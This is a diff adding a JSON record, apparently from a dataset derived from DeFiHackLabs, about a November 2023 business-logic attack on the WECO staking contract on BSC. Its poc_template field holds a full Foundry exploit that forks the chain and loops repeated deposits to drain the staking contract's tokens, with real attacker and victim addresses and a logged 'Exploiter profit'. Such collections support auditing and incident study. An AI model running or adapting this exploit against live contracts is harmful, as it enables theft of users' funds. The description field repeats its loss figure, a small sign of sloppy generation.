@@ -1,0 +1,28 @@
+{
+  "id": "defihack_20231116_weco",
+  "slug": "weco_businesslogicfl",
+  "vuln_type": "Business Logic Flaw",
+  "protocol_name": "WECO",
+  "attack_date": "2023-11-16",
+  "tags": [
+    "DeFiHackLabs",
+    "defihacklabs",
+    "real-attack",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "WECO - Business Logic Flaw - Lost: ~$18K - Lost: ~$18K",
+  "poc_template": "// SPDX-License-Identifier: UNLICENSED\npragma solidity ^0.8.10;\n\nimport \"./../basetest.sol\";\nimport \"./../interface.sol\";\n\n// @KeyInfo - Total Lost : ~$18K\n// Attacker : https://bscscan.com/address/0xf5f21746ff9351f16a42fa272d7707cc35760e4b\n// Attack Contract : https://bscscan.com/address/0x76c8a674e814f5bd806fe6dd9975446a76056c1a\n// Vulnerable Contract : https://bscscan.com/address/0xd672b766d66662f5c6fd798a999e1193a7945451\n// Attack Tx : https://app.blocksec.com/explorer/tx/BSC/0x2040a481c933b50ee31aba257c2041c48bb7a0b4bf4b4fad1ac165f19c4269e8\n\n// @Info\n// Vulnerable Contract Code : https://bscscan.com/address/0xd672b766d66662f5c6fd798a999e1193a7945451#code#L871\n// https://bscscan.com/address/0xd672b766d66662f5c6fd798a999e1193a7945451#code#L599\n\n// @Analysis\n// Post-mortem :\n// Twitter Guy : https://x.com/MetaSec_xyz/status/1725311048625041887\n// Hacking God :\n\ninterface IWECOStaking {\n    function deposit(uint256 _amount, uint256 _weeksLocked) external;\n}\n\ncontract WECOExploit is Test {\n    IWECOStaking private constant WECOStaking = IWECOStaking(0xd672b766D66662F5C6fd798a999e1193a7945451);\n    IERC20 private constant WECOIN = IERC20(0x5d37ABAFd5498B0E7af753a2E83bd4F0335AA89F);\n\n    uint256 private constant blocknumToForkFrom = 33_549_937;\n\n    function setUp() public {\n        vm.createSelectFork(\"bsc\", blocknumToForkFrom);\n        vm.label(address(WECOStaking), \"WECOStaking\");\n        vm.label(address(WECOIN), \"WECOIN\");\n    }\n\n    function testExploit() public {\n        // Initial WECOIN balance. There was a transfer of WECOIN tokens from exploiter to attack contract\n        // https://app.blocksec.com/explorer/tx/bsc/0x6129e18fdba3b4d3f1e6c3c9c448cafcbee5b5c82e4bbb69a404360f0e579051\n        deal(address(WECOIN), address(this), 25_000_001 ether);\n        uint256 WECOINBeforeBalance = WECOIN.balanceOf(address(this));\n        WECOIN.approve(address(WECOStaking), type(uint256).max);\n        WECOStaking.deposit(WECOIN.balanceOf(address(this)) - 1 ether, 0);\n        uint256 WECOBalanceBeforeSecondDeposit = WECOIN.balanceOf(address(this));\n        WECOStaking.deposit(WECOIN.balanceOf(address(this)), 0);\n        uint256 WECOBalanceAfterSecondDeposit = WECOIN.balanceOf(address(this));\n        uint256 WECOStakingBalance = WECOIN.balanceOf(address(WECOStaking));\n\n        uint256 i;\n        while (i < WECOStakingBalance / (WECOBalanceAfterSecondDeposit - WECOBalanceBeforeSecondDeposit)) {\n            (bool success,) = address(WECOStaking).call(abi.encodeCall(WECOStaking.deposit, (1 ether, 0)));\n            if (success == false) {\n                break;\n            } else {\n                ++i;\n            }\n        }\n        emit log_named_decimal_uint(\n            \"Exploiter profit (in WECOIN) after attack\",\n            WECOIN.balanceOf(address(this)) - WECOINBeforeBalance,\n            WECOIN.decimals()\n        );\n    }\n}\n",
+  "metadata": {
+    "attacker": "",
+    "attack_contract": "",
+    "victim_contract": "",
+    "attack_tx": "",
+    "references": [],
+    "sol_path": "src/test/2023-11/WECO_exp.sol",
+    "source_repo": "DeFiHackLabs",
+    "is_unlisted": false,
+    "lost_amount": "~$18K"
+  }
+}
